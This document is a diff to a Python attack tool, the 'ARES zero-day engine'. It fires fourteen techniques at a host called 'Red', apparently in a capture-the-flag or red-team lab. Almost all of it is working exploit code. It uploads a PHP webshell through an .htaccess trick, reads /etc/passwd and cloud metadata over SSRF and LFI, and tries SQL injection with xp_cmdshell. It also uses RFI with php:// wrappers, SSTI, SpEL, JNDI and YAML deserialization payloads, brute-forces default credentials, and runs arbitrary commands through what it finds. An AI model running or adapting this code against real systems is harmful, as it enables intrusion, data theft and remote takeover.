+                if code == 200:
+                    if _is_rce_confirmed(body):
+                        log.info(f'    [RCE] {ptype} on {ep}?{param}=')
+                        _record_vuln(vulns, url, f'{base}{ep}', param,
+                                     payload, ptype, body, True, technique_id=tid)
+                        STATE['techniques_succeeded'] += 1
+                        return
+                    elif '49' in body:
+                        log.info(f'    [EVAL] {ptype} on {ep}?{param}= (49 = 7*7)')
+                        _record_vuln(vulns, url, f'{base}{ep}', param,
+                                     payload, ptype, body, False, technique_id=tid)
+                        STATE['techniques_succeeded'] += 1
+
+        # POST-based SSTI
+        for payload, ptype, tid in ssti_payloads[:3]:
+            STATE['techniques_tried'] += 1
+            url = f'{base}{ep}'
+            post_data = json.dumps({'template': payload, 'content': payload})
+            code, body = http_post(url, data=post_data,
+                                   content_type='application/json')
+            if code == 200 and _is_rce_confirmed(body):
+                log.info(f'    [RCE] {ptype} POST on {ep}')
+                _record_vuln(vulns, url, url, 'body',
+                             payload, ptype, body, True, technique_id=tid)
+                STATE['techniques_succeeded'] += 1
+                return
+
+
+# -------------------------------------------------------------------
+#  TECHNIQUE 7: Upload chain -- .htaccess + .inc webshell
+#  Covers ARES-0010
+# -------------------------------------------------------------------
+
+def _technique_upload_chain(base: str, endpoints: dict, vulns: list):
+    """Two-step upload: .htaccess to enable .inc, then upload .inc webshell."""
+    log.info('  [T7-UPLOAD] Testing upload chain (.htaccess + .inc)...')
+
+    upload_endpoints = ['/upload', '/api/upload', '/?action=upload',
+                        '/files/upload', '/api/files']
+
+    htaccess_content = 'AddType application/x-httpd-php .inc\n'
+    webshell_content = '<?php echo shell_exec($_GET["cmd"]); ?>'
+
+    for ep in upload_endpoints:
+        url = f'{base}{ep}'
+
+        # Step 1: Upload .htaccess
+        STATE['techniques_tried'] += 1
+        boundary = '----NEMESIS' + os.urandom(8).hex()
+        htaccess_body = (
+            f'--{boundary}\r\n'
+            f'Content-Disposition: form-data; name="file"; filename=".htaccess"\r\n'
+            f'Content-Type: application/octet-stream\r\n\r\n'
+            f'{htaccess_content}\r\n'
+            f'--{boundary}--\r\n'
+        )
+        code1, body1 = http_post(url, data=htaccess_body,
+                                 content_type=f'multipart/form-data; boundary={boundary}')
+
+        if code1 not in (200, 201):
+            continue
+
+        log.info(f'    [UPLOAD] .htaccess uploaded to {ep}')
+
+        # Step 2: Upload .inc webshell
+        STATE['techniques_tried'] += 1
+        boundary2 = '----NEMESIS' + os.urandom(8).hex()
+        webshell_body = (
+            f'--{boundary2}\r\n'
+            f'Content-Disposition: form-data; name="file"; filename="shell.inc"\r\n'
+            f'Content-Type: application/octet-stream\r\n\r\n'
+            f'{webshell_content}\r\n'
+            f'--{boundary2}--\r\n'
+        )
+        code2, body2 = http_post(url, data=webshell_body,
+                                 content_type=f'multipart/form-data; boundary={boundary2}')
+
+        if code2 not in (200, 201):
+            continue
+
+        log.info(f'    [UPLOAD] shell.inc uploaded to {ep}')
+
+        # Step 3: Try to execute the webshell
+        STATE['techniques_tried'] += 1
+        shell_paths = ['/uploads/shell.inc', '/files/shell.inc',
+                       '/upload/shell.inc', '/shell.inc']
+        for shell_path in shell_paths:
+            shell_url = f'{base}{shell_path}?cmd=id'
+            code3, body3 = http_get(shell_url)
+            if code3 == 200 and _is_rce_confirmed(body3):
+                log.info(f'    [RCE] Upload chain RCE at {shell_path}')
+                _record_vuln(vulns, shell_url, f'{base}{shell_path}', 'cmd',
+                             '.htaccess + .inc webshell', 'upload_chain_rce',
+                             body3, True,
+                             chain='htaccess_upload -> inc_webshell -> RCE',
+                             technique_id='ARES-0010')
+                STATE['techniques_succeeded'] += 1
+                return
+
+
+# -------------------------------------------------------------------
+#  TECHNIQUE 8: SSRF -- file:///etc/passwd
+#  Covers ARES-0004, ARES-0007
+# -------------------------------------------------------------------
+
+def _technique_ssrf(base: str, endpoints: dict, vulns: list):
+    """SSRF with file:// and http:// protocols for local file read and pivoting."""
+    log.info('  [T8-SSRF] Testing SSRF techniques...')
+
+    ssrf_endpoints = ['/api/proxy', '/api/data.php', '/api/files',
+                      '/download', '/import', '/api/fetch', '/fetch',
+                      '/api/url', '/proxy']
+    ssrf_params = ['url', 'target', 'path', 'file', 'fetch', 'src',
+                   'dest', 'uri', 'redirect']
+    ssrf_payloads = [
+        ('file:///etc/passwd', 'ssrf_file_passwd', 'ARES-0004'),
+        ('file:///etc/hostname', 'ssrf_file_hostname', 'ARES-0004'),
+        ('file:///flag.txt', 'ssrf_file_flag', 'ARES-0004'),
+        ('file:///app/flag.txt', 'ssrf_file_app_flag', 'ARES-0004'),
+        ('file:///proc/self/environ', 'ssrf_proc_environ', 'ARES-0007'),
+        ('http://127.0.0.1:9200/diag?cmd=id', 'ssrf_internal_rce', 'ARES-0007'),
+        ('http://localhost:9200/debug/eval?code=id', 'ssrf_internal_eval', 'ARES-0007'),
+        (f'http://{RED_HOST}:9200/diag?cmd=id', 'ssrf_self_rce', 'ARES-0007'),
+        ('http://169.254.169.254/latest/meta-data/', 'ssrf_cloud_metadata', 'ARES-0007'),
+    ]
+
+    # Also try with action=fetch parameter style (ARES-0004)
+    fetch_urls = [f'{base}/api/data.php?action=fetch']
+
+    for ep in ssrf_endpoints:
+        for param in ssrf_params:
+            for payload, ptype, tid in ssrf_payloads:
+                STATE['techniques_tried'] += 1
+                enc = urllib.parse.quote(payload)
+                url = f'{base}{ep}?{param}={enc}'
+                code, body = http_get(url)
+                if code == 200 and len(body.strip()) > 5:
+                    if _is_rce_confirmed(body):
+                        log.info(f'    [RCE] {ptype} on {ep}?{param}=')
+                        _record_vuln(vulns, url, f'{base}{ep}', param,
+                                     payload, ptype, body, True, technique_id=tid)
+                        STATE['techniques_succeeded'] += 1
+                        return
+                    elif _is_file_read(body) or 'flag' in body.lower():
+                        log.info(f'    [FILE] {ptype} on {ep}?{param}=')
+                        _record_vuln(vulns, url, f'{base}{ep}', param,
+                                     payload, ptype, body, False, technique_id=tid)
+                        STATE['techniques_succeeded'] += 1
+
+    # SSRF chaining: use SSRF to reach internal endpoints for RCE
+    for ep in ssrf_endpoints:
+        for param in ['url', 'target', 'path']:
+            internal_rce_targets = [
+                f'http://127.0.0.1:{RED_PORT}/diag?cmd=id',
+                f'http://localhost:{RED_PORT}/debug/eval?code=__import__("os").popen("id").read()',
+                f'http://127.0.0.1:{RED_PORT}/config?data=!!python/object/apply:subprocess.check_output%20[["id"]]',
+            ]
+            for target in internal_rce_targets:
+                STATE['techniques_tried'] += 1
+                enc = urllib.parse.quote(target)
+                url = f'{base}{ep}?{param}={enc}'
+                code, body = http_get(url)
+                if code == 200 and _is_rce_confirmed(body):
+                    log.info(f'    [RCE] SSRF chain RCE via {ep} -> internal')
+                    _record_vuln(vulns, url, f'{base}{ep}', param,
+                                 target, 'ssrf_chain_rce', body, True,
+                                 chain=f'SSRF via {ep} -> internal RCE',
+                                 technique_id='ARES-0007')
+                    STATE['techniques_succeeded'] += 1
+                    return
+
+
+# -------------------------------------------------------------------
+#  TECHNIQUE 9: LFI -- path traversal with filter bypasses
+#  Covers ARES-0004 variants
+# -------------------------------------------------------------------
+
+def _technique_lfi(base: str, endpoints: dict, vulns: list):
+    """LFI with multiple traversal bypass variants."""
+    log.info('  [T9-LFI] Testing local file inclusion...')
+
+    lfi_endpoints = ['/backup', '/api/files', '/download', '/api/proxy',
+                     '/file', '/read', '/view', '/api/read', '/api/download']
+    lfi_params = ['file', 'path', 'name', 'input', 'page', 'f',
+                  'doc', 'backup', 'src']
+    lfi_payloads = [
+        ('....//....//....//etc/passwd', 'lfi_double_dot', 'ARES-0004'),
+        ('..%252f..%252f..%252fetc/passwd', 'lfi_double_encode', 'ARES-0004'),
+        ('....//....//....//flag.txt', 'lfi_flag', 'ARES-0004'),
+        ('../../../etc/passwd', 'lfi_basic', 'ARES-0004'),
+        ('..%2f..%2f..%2fetc/passwd', 'lfi_url_encode', 'ARES-0004'),
+        ('/etc/passwd', 'lfi_absolute', 'ARES-0004'),
+        ('/flag.txt', 'lfi_flag_absolute', 'ARES-0004'),
+        ('....//....//....//proc/self/environ', 'lfi_proc', 'ARES-0004'),
+        ('%2e%2e%2f%2e%2e%2f%2e%2e%2fetc/passwd', 'lfi_full_encode', 'ARES-0004'),
+        ('..\\..\\..\\etc/passwd', 'lfi_backslash', 'ARES-0004'),
+    ]
+
+    for ep in lfi_endpoints:
+        for param in lfi_params:
+            for payload, ptype, tid in lfi_payloads:
+                STATE['techniques_tried'] += 1
+                enc = urllib.parse.quote(payload)
+                url = f'{base}{ep}?{param}={enc}'
+                code, body = http_get(url)
+                if code == 200 and len(body.strip()) > 10:
+                    if _is_file_read(body):
+                        log.info(f'    [FILE] {ptype} on {ep}?{param}=')
+                        _record_vuln(vulns, url, f'{base}{ep}', param,
+                                     payload, ptype, body, False, technique_id=tid)
+                        STATE['techniques_succeeded'] += 1
+                    elif 'flag' in body.lower() or 'FLAG' in body:
+                        log.info(f'    [FLAG] {ptype} on {ep}?{param}= -> flag content!')
+                        _record_vuln(vulns, url, f'{base}{ep}', param,
+                                     payload, ptype, body, False, technique_id=tid)
+                        STATE['techniques_succeeded'] += 1
+                    elif _is_rce_confirmed(body):
+                        log.info(f'    [RCE] {ptype} on {ep}?{param}=')
+                        _record_vuln(vulns, url, f'{base}{ep}', param,
+                                     payload, ptype, body, True, technique_id=tid)
+                        STATE['techniques_succeeded'] += 1
+                        return
+
+
+# -------------------------------------------------------------------
+#  TECHNIQUE 10: SQLi -- error-based + UNION
+#  Covers ARES-0006
+# -------------------------------------------------------------------
+
+def _technique_sqli(base: str, endpoints: dict, vulns: list):
+    """SQL injection with error-based and UNION-based techniques."""
+    log.info('  [T10-SQLI] Testing SQL injection...')
+
+    sqli_endpoints = ['/search.php', '/api/search', '/search', '/api/query',
+                      '/api/data', '/users', '/api/users', '/login']
+    sqli_params = ['q', 'query', 'search', 'id', 'user', 'username',
+                   'name', 'keyword', 'term']
+    sqli_payloads = [
+        ("' AND EXTRACTVALUE(1,CONCAT(0x7e,'NEMESIS_RCE'))--", 'sqli_extractvalue', 'ARES-0006'),
+        ("' UNION SELECT 1,2,3,user(),5--", 'sqli_union', 'ARES-0006'),
+        ("' OR '1'='1", 'sqli_or_bypass', 'ARES-0006'),
+        ("1' ORDER BY 10--", 'sqli_order_probe', 'ARES-0006'),
+        ("' UNION SELECT null,load_file('/etc/passwd'),null--", 'sqli_load_file', 'ARES-0006'),
+        ("'; EXEC xp_cmdshell('id');--", 'sqli_xp_cmdshell', 'ARES-0006'),
+        ("' UNION SELECT null,sys_exec('id'),null--", 'sqli_sys_exec', 'ARES-0006'),
+    ]
+
+    for ep in sqli_endpoints:
+        for param in sqli_params:
+            for payload, ptype, tid in sqli_payloads:
+                STATE['techniques_tried'] += 1
+                enc = urllib.parse.quote(payload)
+                url = f'{base}{ep}?{param}={enc}'
+                code, body = http_get(url)
+                if code == 200:
+                    if _is_rce_confirmed(body):
+                        log.info(f'    [RCE] {ptype} on {ep}?{param}=')
+                        _record_vuln(vulns, url, f'{base}{ep}', param,
+                                     payload, ptype, body, True, technique_id=tid)
+                        STATE['techniques_succeeded'] += 1
+                        return
+                    elif 'NEMESIS_RCE' in body or 'root@' in body:
+                        log.info(f'    [SQLI] {ptype} confirmed on {ep}?{param}=')
+                        _record_vuln(vulns, url, f'{base}{ep}', param,
+                                     payload, ptype, body, False, technique_id=tid)
+                        STATE['techniques_succeeded'] += 1
+                    elif _is_file_read(body):
+                        log.info(f'    [FILE] {ptype} file read on {ep}?{param}=')
+                        _record_vuln(vulns, url, f'{base}{ep}', param,
+                                     payload, ptype, body, False, technique_id=tid)
+                        STATE['techniques_succeeded'] += 1
+
+
+# -------------------------------------------------------------------
+#  TECHNIQUE 11: RFI -- Remote file inclusion
+#  Covers ARES-0009
+# -------------------------------------------------------------------
+
+def _technique_rfi(base: str, endpoints: dict, vulns: list):
+    """Remote file inclusion via http:// in include parameters."""
+    log.info('  [T11-RFI] Testing remote file inclusion...')
+
+    rfi_endpoints = ['/', '/?action=files', '/index.php', '/page.php',
+                     '/include.php', '/api/include', '/api/load']
+    rfi_params = ['f', 'file', 'page', 'include', 'path', 'src',
+                  'load', 'template', 'module']
+    # Use benign external URL that would return PHP code in real scenario
+    rfi_payloads = [
+        ('http://127.0.0.1/shell.txt', 'rfi_local_http', 'ARES-0009'),
+        ('data://text/plain;base64,PD9waHAgc3lzdGVtKCdpZCcpOyA/Pg==',
+         'rfi_data_wrapper', 'ARES-0009'),
+        ('php://input', 'rfi_php_input', 'ARES-0009'),
+        ('php://filter/convert.base64-encode/resource=/etc/passwd',
+         'rfi_php_filter', 'ARES-0009'),
+        ('expect://id', 'rfi_expect', 'ARES-0009'),
+    ]
+
+    for ep in rfi_endpoints:
+        for param in rfi_params:
+            for payload, ptype, tid in rfi_payloads:
+                STATE['techniques_tried'] += 1
+                enc = urllib.parse.quote(payload)
+                url = f'{base}{ep}&{param}={enc}' if '?' in ep else f'{base}{ep}?{param}={enc}'
+                code, body = http_get(url)
+                if code == 200 and len(body.strip()) > 10:
+                    if _is_rce_confirmed(body):
+                        log.info(f'    [RCE] {ptype} on {ep}?{param}=')
+                        _record_vuln(vulns, url, f'{base}{ep}', param,
+                                     payload, ptype, body, True, technique_id=tid)
+                        STATE['techniques_succeeded'] += 1
+                        return
+                    elif _is_file_read(body) or 'cm9vd' in body:  # base64 of 'root'
+                        log.info(f'    [FILE] {ptype} on {ep}?{param}=')
+                        _record_vuln(vulns, url, f'{base}{ep}', param,
+                                     payload, ptype, body, False, technique_id=tid)
+                        STATE['techniques_succeeded'] += 1
+
+    # POST-based RFI with php://input
+    for ep in rfi_endpoints:
+        STATE['techniques_tried'] += 1
+        url = f'{base}{ep}' if '?' not in ep else f'{base}{ep}'
+        code, body = http_post(url, data='<?php system("id"); ?>',
+                               content_type='application/x-httpd-php')
+        if code == 200 and _is_rce_confirmed(body):
+            log.info(f'    [RCE] RFI php://input POST on {ep}')
+            _record_vuln(vulns, url, url, 'body',
+                         'php://input POST', 'rfi_input_post', body, True,
+                         technique_id='ARES-0009')
+            STATE['techniques_succeeded'] += 1
+            return
+
+
+# -------------------------------------------------------------------
+#  TECHNIQUE 12: Default credentials
+#  Covers ARES-0014
+# -------------------------------------------------------------------
+
+def _technique_default_creds(base: str, endpoints: dict, vulns: list):
+    """Test for default/weak credentials on login endpoints."""
+    log.info('  [T12-CREDS] Testing default credentials...')
+
+    cred_pairs = [
+        ('admin', 'admin'),
+        ('admin', 'password'),
+        ('admin', 'admin123'),
+        ('root', 'root'),
+        ('root', 'toor'),
+        ('admin', ''),
+        ('test', 'test'),
+    ]
+
+    login_endpoints = ['/wp-login.php', '/login', '/api/login',
+                       '/admin/login', '/auth', '/api/auth',
+                       '/signin', '/api/signin']
+
+    for ep in login_endpoints:
+        for username, password in cred_pairs:
+            STATE['techniques_tried'] += 1
+            url = f'{base}{ep}'
+            post_data = urllib.parse.urlencode({
+                'log': username, 'pwd': password,
+                'username': username, 'password': password,
+            })
+            code, body = http_post(url, data=post_data,
+                                   content_type='application/x-www-form-urlencoded')
+            if code == 200 and ('dashboard' in body.lower() or 'welcome' in body.lower()
+                                or 'admin' in body.lower()):
+                log.info(f'    [CREDS] Default creds {username}:{password} on {ep}')
+                _record_vuln(vulns, url, url, 'login',
+                             f'{username}:{password}', 'default_creds', body, False,
+                             technique_id='ARES-0014')
+                STATE['techniques_succeeded'] += 1
+                break
+
+            # Also try as GET params
+            STATE['techniques_tried'] += 1
+            url2 = f'{base}{ep}?username={username}&password={password}'
+            code2, body2 = http_get(url2)
+            if code2 == 200 and ('dashboard' in body2.lower() or 'welcome' in body2.lower()):
+                log.info(f'    [CREDS] Default creds GET {username}:{password} on {ep}')
+                _record_vuln(vulns, url2, f'{base}{ep}', 'login',
+                             f'{username}:{password}', 'default_creds_get', body2, False,
+                             technique_id='ARES-0014')
+                STATE['techniques_succeeded'] += 1
+                break
+
+
+# -------------------------------------------------------------------
+#  TECHNIQUE 13: Direct file access
+#  Covers ARES-0005
+# -------------------------------------------------------------------
+
+def _technique_direct_access(base: str, endpoints: dict, vulns: list):
+    """Direct access to sensitive files in webroot."""
+    log.info('  [T13-DIRECT] Testing direct file access...')
+
+    sensitive_files = [
+        '/flag.txt', '/.env', '/config.php', '/wp-config.php',
+        '/.git/config', '/.htpasswd', '/backup.sql', '/dump.sql',
+        '/phpinfo.php', '/info.php', '/server-status', '/server-info',
+        '/robots.txt', '/sitemap.xml', '/.DS_Store', '/web.config',
+        '/crossdomain.xml', '/.well-known/security.txt',
+        '/api/flag', '/secret', '/api/secret',
+    ]
+
+    for filepath in sensitive_files:
+        STATE['techniques_tried'] += 1
+        url = f'{base}{filepath}'
+        code, body = http_get(url)
+        if code == 200 and len(body.strip()) > 0:
+            is_flag = 'flag' in filepath.lower()
+            has_secrets = any(x in body.lower() for x in ['password', 'secret', 'key=', 'token'])
+            if _is_file_read(body) or is_flag or has_secrets or _is_rce_confirmed(body):
+                log.info(f'    [DIRECT] Sensitive file at {filepath} ({len(body)}b)')
+                _record_vuln(vulns, url, url, 'direct',
+                             filepath, 'direct_access', body, False,
+                             technique_id='ARES-0005')
+                STATE['techniques_succeeded'] += 1
+
+
+# -------------------------------------------------------------------
+#  TECHNIQUE 14: SpEL injection via header
+#  (Additional coverage for ARES-0013 beyond technique 3)
+# -------------------------------------------------------------------
+
+def _technique_spel_header(base: str, endpoints: dict, vulns: list):
+    """Spring Cloud Function SpEL injection via routing-expression header."""
+    log.info('  [T14-SPEL] Testing SpEL header injection...')
+
+    spel_payloads = [
+        'T(java.lang.Runtime).getRuntime().exec("id")',
+        'T(java.lang.Runtime).getRuntime().exec(new String[]{"id"})',
+        'new java.util.Scanner(T(java.lang.Runtime).getRuntime().exec("id").getInputStream()).useDelimiter("\\\\A").next()',
+    ]
+
+    spel_endpoints = ['/api/config', '/api/eval', '/functionRouter',
+                      '/', '/api/exec', '/api/run']
+
+    for ep in spel_endpoints:
+        for payload in spel_payloads:
+            STATE['techniques_tried'] += 1
+            url = f'{base}{ep}'
+            code, body = http_post(url, data='{}',
+                                   content_type='application/json',
+                                   extra_headers={
+                                       'spring.cloud.function.routing-expression': payload
+                                   })
+            if code == 200 and _is_rce_confirmed(body):
+                log.info(f'    [RCE] SpEL POST header on {ep}')
+                _record_vuln(vulns, url, url, 'routing-expression',
+                             payload, 'spel_header_post', body, True,
+                             technique_id='ARES-0013')
+                STATE['techniques_succeeded'] += 1
+                return
+
+
+# -------------------------------------------------------------------
+#  MASTER SCANNER: scan_red_for_vulnerabilities()
+#  Runs ALL 14 techniques
+# -------------------------------------------------------------------
+
+def scan_red_for_vulnerabilities():
+    """Run ARES zero-day engine with ALL 14 confirmed techniques against Red.
+
+    Techniques (from confirmed.json ARES-0001 through ARES-0014):
+      T1:  CMDi -- newline, IFS, tab, pipe, backtick, $()
+      T2:  YAML deserialization -- !!python/object/apply, !!python/object/new:
+      T3:  Expression injection -- ${runtime}, ${jndi:ldap://...}, SpEL
+      T4:  Auth bypass -- headers, cookies, GET params + chained CMDi
+      T5:  Token cracking -- leaked secrets, JWT alg:none bypass
+      T6:  SSTI -- multiple template engine payloads
+      T7:  Upload chain -- .htaccess + .inc webshell
+      T8:  SSRF -- file://, http:// internal pivot, cloud metadata
+      T9:  LFI -- double-dot bypass, encoding variants
+      T10: SQLi -- error-based EXTRACTVALUE, UNION, file read
+      T11: RFI -- remote include, php wrappers
+      T12: Default creds -- common username/password pairs
+      T13: Direct file access -- flags, configs, backups
+      T14: SpEL header injection -- Spring routing-expression
     """
-    log.info(f'Launching ARES zero-day engine against Red at {RED_HOST}:{RED_PORT}...')
+    base = f'http://{RED_HOST}:{RED_PORT}'
+    log.info(f'Launching ARES zero-day engine (14 techniques) against Red at {base}...')
+    log_event('scan', f'ARES scanner starting - 14 techniques against {base}', 'critical')
     vulns = []
 
-    # Phase A: Crawl Red to discover endpoints — expanded surface
+    STATE['techniques_tried'] = 0
+    STATE['techniques_succeeded'] = 0
+
+    # Phase A: Discover endpoints
+    log.info('  Phase A: Endpoint discovery...')
     discovered_endpoints = {}
     root_paths = [
         '/', '/health', '/status', '/api', '/diag', '/config',
@@ -713,10 +1642,14 @@ def scan_red_for_vulnerabilities():
         '/debug/eval', '/api/proxy', '/backup', '/template', '/upload',
         '/api/exec', '/api/config', '/api/debug', '/shell', '/eval',
         '/api/render', '/api/files', '/download', '/import', '/export',
+        '/api/eval', '/api/log', '/api/import', '/api/health',
+        '/api/status', '/api/admin', '/search.php', '/login',
+        '/wp-login.php', '/api/data.php', '/ping.php', '/admin/',
+        '/flag.txt', '/.env', '/api/search', '/api/query',
     ]
 
     for path in root_paths:
-        url = f'http://{RED_HOST}:{RED_PORT}{path}'
+        url = f'{base}{path}'
         code, body = http_get(url)
         if code in (200, 403, 500):
             discovered_endpoints[path] = {'status': code, 'body': body[:500]}
@@ -725,7 +1658,7 @@ def scan_red_for_vulnerabilities():
                 # Spider links from this page
                 for href in re.findall(r'href=["\']([^"\']+)["\']', body):
                     if href.startswith('/') and href not in discovered_endpoints:
-                        c2, b2 = http_get(f'http://{RED_HOST}:{RED_PORT}{href}')
+                        c2, b2 = http_get(f'{base}{href}')
                         if c2 in (200, 403, 500):
                             discovered_endpoints[href] = {'status': c2, 'body': b2[:500]}
                             if c2 == 200:
@@ -735,78 +1668,91 @@ def scan_red_for_vulnerabilities():
     log_event('scan', f'Discovered {len(discovered_endpoints)} endpoints on Red', 'info',
               {'endpoints': list(discovered_endpoints.keys())})
 
-    # Phase B: Behavioral probing — multiple exploit techniques per endpoint
-    diagnostics = [
-        ('id', 'cmdi_direct'),
-        ('%0aid', 'cmdi_newline'),
-        ('id\nwhoami', 'cmdi_newline_chain'),
-        ('$(id)', 'cmdi_subst'),
-        ('`id`', 'cmdi_backtick'),
-        (';id', 'cmdi_semicolon'),
-        ('|id', 'cmdi_pipe'),
-        ('${IFS}id', 'cmdi_ifs'),
-        ('!!python/object/apply:subprocess.check_output [["id"]]', 'yaml_rce'),
-        ("' OR '1'='1", 'sqli'),
-        ('{{7*7}}', 'ssti'),
-        ('{{config.__class__.__init__.__globals__}}', 'ssti_globals'),
-        ('__import__("os").popen("id").read()', 'eval_rce'),
-    ]
+    # Phase B: Run ALL 14 techniques
+    log.info('  Phase B: Running all 14 zero-day techniques...')
 
-    for path, ep_info in discovered_endpoints.items():
-        if ep_info['status'] != 200:
-            continue
-        body_text = ep_info.get('body', '')
+    _technique_cmdi(base, discovered_endpoints, vulns)
+    _technique_yaml_deser(base, discovered_endpoints, vulns)
+    _technique_expression_injection(base, discovered_endpoints, vulns)
+    _technique_auth_bypass(base, discovered_endpoints, vulns)
+    _technique_token_cracking(base, discovered_endpoints, vulns)
+    _technique_ssti(base, discovered_endpoints, vulns)
+    _technique_upload_chain(base, discovered_endpoints, vulns)
+    _technique_ssrf(base, discovered_endpoints, vulns)
+    _technique_lfi(base, discovered_endpoints, vulns)
+    _technique_sqli(base, discovered_endpoints, vulns)
+    _technique_rfi(base, discovered_endpoints, vulns)
+    _technique_default_creds(base, discovered_endpoints, vulns)
+    _technique_direct_access(base, discovered_endpoints, vulns)
+    _technique_spel_header(base, discovered_endpoints, vulns)
 
-        # Extract params from the endpoint
-        params_found = set()
-        for m in re.findall(r'[?&]([a-zA-Z_]+)=', body_text):
-            params_found.add(m)
-        # Common dangerous param names
-        params_found.update(['cmd', 'command', 'exec', 'data', 'input', 'query',
-                             'file', 'path', 'url', 'target', 'template', 'code'])
-
-        for param in params_found:
-            for payload, probe_type in diagnostics:
-                enc = urllib.parse.quote(payload)
-                test_url = f'http://{RED_HOST}:{RED_PORT}{path}?{param}={enc}'
-                code, body = http_get(test_url)
-
-                # RCE indicators
-                if code == 200 and ('uid=' in body or 'gid=' in body):
-                    log.info(f'  [RCE FOUND] {probe_type} on {path}?{param}= -> uid detected!')
-                    vulns.append({
-                        'url': test_url,
-                        'base_url': f'http://{RED_HOST}:{RED_PORT}{path}',
-                        'param': param,
-                        'payload': payload,
-                        'type': probe_type,
-                        'body': body[:200],
-                        'rce': True,
-                    })
-                    log_event('scan', f'VULNERABILITY: {probe_type} on {path}?{param}= - RCE confirmed', 'critical',
-                              {'path': path, 'param': param, 'type': probe_type})
-                    break  # Found RCE on this param, move on
-
-                # File read indicators
-                elif code == 200 and ('root:' in body and '/bin/' in body):
-                    log.info(f'  [FILE_READ] {probe_type} on {path}?{param}=')
-                    vulns.append({'url': test_url, 'param': param, 'type': probe_type,
-                                  'body': body[:200], 'rce': False})
-
-    # Phase C: Exploit chaining — use SSRF/file-read to find creds, then RCE
+    # Phase C: Legacy generic probe (backward compat fallback)
     if not any(v.get('rce') for v in vulns):
-        log.info('  No direct RCE — attempting exploit chaining...')
+        log.info('  Phase C: Fallback generic parameter probing...')
+        diagnostics = [
+            ('id', 'cmdi_direct'),
+            ('%0aid', 'cmdi_newline'),
+            ('$(id)', 'cmdi_subst'),
+            ('`id`', 'cmdi_backtick'),
+            ('!!python/object/apply:subprocess.check_output [["id"]]', 'yaml_rce'),
+            ("' OR '1'='1", 'sqli'),
+            ('{{7*7}}', 'ssti'),
+            ('__import__("os").popen("id").read()', 'eval_rce'),
+        ]
+        for path, ep_info in discovered_endpoints.items():
+            if ep_info['status'] != 200:
+                continue
+            body_text = ep_info.get('body', '')
+            params_found = set()
+            for m in re.findall(r'[?&]([a-zA-Z_]+)=', body_text):
+                params_found.add(m)
+            params_found.update(['cmd', 'command', 'exec', 'data', 'input', 'query',
+                                 'file', 'path', 'url', 'target', 'template', 'code'])
+            for param in params_found:
+                for payload, probe_type in diagnostics:
+                    enc = urllib.parse.quote(payload)
+                    test_url = f'{base}{path}?{param}={enc}'
+                    code, body = http_get(test_url)
+                    if code == 200 and _is_rce_confirmed(body):
+                        log.info(f'  [RCE FOUND] {probe_type} on {path}?{param}=')
+                        vulns.append({
+                            'url': test_url,
+                            'base_url': f'{base}{path}',
+                            'param': param,
+                            'payload': payload,
+                            'type': probe_type,
+                            'body': body[:200],
+                            'rce': True,
+                        })
+                        log_event('scan', f'VULNERABILITY: {probe_type} on {path}?{param}= - RCE confirmed',
+                                  'critical', {'path': path, 'param': param, 'type': probe_type})
+                        break
+
+    # Phase D: Exploit chaining if no RCE yet
+    if not any(v.get('rce') for v in vulns):
+        log.info('  Phase D: Attempting exploit chaining...')
         chain_vulns = _attempt_exploit_chaining(discovered_endpoints)
         vulns.extend(chain_vulns)
 
-    # Phase D: AI-assisted exploit generation if still no RCE
+    # Phase E: AI-assisted exploit generation as last resort
     if not any(v.get('rce') for v in vulns):
-        log.info('  No RCE found via probing — asking AI to generate targeted exploits...')
+        log.info('  Phase E: AI-assisted exploit generation...')
         ai_vulns = _ai_generate_exploits(discovered_endpoints)
         vulns.extend(ai_vulns)
 
     rce_count = sum(1 for v in vulns if v.get('rce'))
-    log.info(f'  Scan complete: {len(vulns)} vulns found, {rce_count} with RCE')
+    log.info(f'  Scan complete: {len(vulns)} vulns, {rce_count} RCE, '
+             f'{STATE["techniques_tried"]} probes, {STATE["techniques_succeeded"]} hits')
+    log_event('scan', f'Scan complete: {len(vulns)} vulns, {rce_count} RCE', 'info',
+              {'total_vulns': len(vulns), 'rce_count': rce_count,
+               'techniques_tried': STATE['techniques_tried'],
+               'techniques_succeeded': STATE['techniques_succeeded']})
+
+    STATE['vulns_found'] = [
+        {'type': v.get('type'), 'rce': v.get('rce'), 'url': v.get('url', '')[:80]}
+        for v in vulns
+    ]
+
     return vulns
 
 
@@ -934,7 +1880,7 @@ def exploit_red_cmdi(vuln_or_url, command: str) -> tuple[bool, str]:
     # Choose bypass technique based on what worked
     if 'newline' in probe_type or probe_type == 'cmdi_direct':
         payload = f'id\n{command}'
-    elif 'subst' in probe_type:
+    elif 'subst' in probe_type or 'subshell' in probe_type:
         payload = f'$(echo;{command})'
     elif 'backtick' in probe_type:
         payload = f'`echo;{command}`'
@@ -944,16 +1890,42 @@ def exploit_red_cmdi(vuln_or_url, command: str) -> tuple[bool, str]:
         payload = f'|{command}'
     elif 'ifs' in probe_type:
         payload = f'${{IFS}}{command}'
+    elif 'tab' in probe_type:
+        payload = f'\t{command}'
     elif 'eval' in probe_type or 'ssrf' in probe_type:
         payload = f'__import__("os").popen("{command}").read()'
+    elif 'yaml' in probe_type:
+        payload = f'!!python/object/apply:subprocess.check_output [["{command}"]]'
+    elif 'expr' in probe_type or 'spel' in probe_type:
+        payload = f'T(java.lang.Runtime).getRuntime().exec("{command}")'
+    elif 'ssti' in probe_type:
+        payload = "{{config.__class__.__init__.__globals__['os'].popen('" + command + "').read()}}"
+    elif 'auth_bypass' in probe_type:
+        # Use the auth bypass chain
+        payload = command
+        param = 'cmd'
+    elif 'upload' in probe_type:
+        payload = command
+        param = 'cmd'
     else:
         payload = f'id\n{command}'
 
     enc = urllib.parse.quote(payload)
     exploit_url = f'{base_url}?{param}={enc}'
 
+    # For auth_bypass_cmdi, include the bypass headers
+    extra_hdrs = None
+    if 'auth_bypass' in probe_type:
+        extra_hdrs = {'X-Forwarded-For': '127.0.0.1', 'X-Admin': 'true', 'X-Role': 'admin'}
+    elif 'spel' in probe_type and 'header' in probe_type:
+        extra_hdrs = {'spring.cloud.function.routing-expression': payload}
+        exploit_url = base_url
+    elif 'jndi' in probe_type and 'header' in probe_type:
+        extra_hdrs = {'User-Agent': payload}
+        exploit_url = base_url
+
     log.info(f'  [EXPLOIT] {base_url}?{param}= [{probe_type}] cmd={command[:40]}')
-    code, body = http_get(exploit_url, timeout=10)
+    code, body = http_get(exploit_url, timeout=10, extra_headers=extra_hdrs)
 
     if code == 200:
         try:
@@ -967,6 +1939,54 @@ def exploit_red_cmdi(vuln_or_url, command: str) -> tuple[bool, str]:
